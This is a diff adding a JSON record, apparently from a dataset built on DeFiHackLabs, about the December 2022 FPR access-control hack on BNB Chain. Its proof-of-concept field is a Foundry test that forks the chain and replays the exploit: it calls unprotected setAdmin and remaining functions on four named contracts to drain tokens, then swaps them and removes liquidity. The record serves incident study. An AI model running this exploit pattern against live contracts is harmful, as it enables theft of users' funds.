@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221214_fpr",
+  "slug": "fpr_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "- FPR",
+  "attack_date": "2022-12-14",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- FPR - Access Control - Lost: $29k - Lost: $29k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$29k\n// Attacker : https://bscscan.com/address/0xE3104e645BC3f6fD821930a6a39EE509a0E87D3b\n// Attack Contract :\n// https://bscscan.com/address/0xe3293F89FD3B9336Ac2d514Ec4a90477ca94b0d8\n// https://bscscan.com/address/0x5Dd07F8b12B8D5dBDF3664c2Fa7c37Da5048b462\n// Attack Tx :\n// https://bscscan.com/tx/0xec1b969e1435a1449dd5179404c54b5c60e49f15a1bf6bf8922e8d2978102f4a\n// https://bscscan.com/tx/0x1b66170220287bd90f72a97368f8dea2420a24c9585e9f39bf236af6d2a7dde6\n// https://bscscan.com/tx/0x43da4322052b045f442cdfc03bcccc797d3bba467beda501222c35d8fd0ebd81\n// https://bscscan.com/tx/0x1f8e814029a073c52a8668e6ff5bb3264445a8b29886cc9e3ca8ed5f89ccacd3\n\n// @Analysis\n// https://twitter.com/peckshield/status/1603226968706936832\n// https://twitter.com/chainlight_io/status/1603282848311480320\n\ninterface VulContract {\n    function setAdmin(\n        address\n    ) external;\n    function remaining(address, address) external;\n}\n\ncontract ContractTest is Test {\n    address[4] vulContracts = [\n        0x81c5664be54d89E725ef155F14cf34e6213297B7,\n        0xE2f0A9B60858f436e1f74d8CdbE03625b9bcc532,\n        0x39eb555f5F7AFd11224ca10E406Dba05B4e21BD3,\n        0xBa5B235CDDaAc2595bcE6BaB79274F57FB82Bf27\n    ];\n    uint256[3] attackBlock = [23_904_153, 23_904_166, 23_904_174];\n    IERC20 constant FPR = IERC20(0xA9c7ec037797DC6E3F9255fFDe422DA6bF96024d);\n    IERC20 constant USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IUniswapV2Router constant router = IUniswapV2Router(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IUniswapV2Pair constant pair = IUniswapV2Pair(0x039D05a19e3436c536bE5c814aaa70FcdbDde58b);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 23_904_152);\n        vm.label(address(FPR), \"FPR token\");\n        vm.label(address(router), \"Router\");\n        vm.label(address(pair), \"Pair\");\n    }\n\n    function testExploit() public {\n        FPR.approve(address(router), type(uint256).max);\n        IERC20(address(pair)).approve(address(router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(FPR);\n        path[1] = address(USDT);\n        for (uint256 i = 0; i < 3; i++) {\n            VulContract(vulContracts[i]).setAdmin(address(this));\n            VulContract(vulContracts[i]).remaining(address(this), address(FPR));\n            console.log(FPR.balanceOf(address(this)));\n            router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                FPR.balanceOf(address(this)), 0, path, address(this), block.timestamp\n            );\n        }\n\n        VulContract(vulContracts[3]).setAdmin(address(this));\n        VulContract(vulContracts[3]).remaining(address(this), address(pair));\n        router.removeLiquidity(\n            address(USDT), address(FPR), pair.balanceOf(address(this)), 0, 0, address(this), block.timestamp\n        );\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            FPR.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-12/FPR_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$29k"
+  }
+}
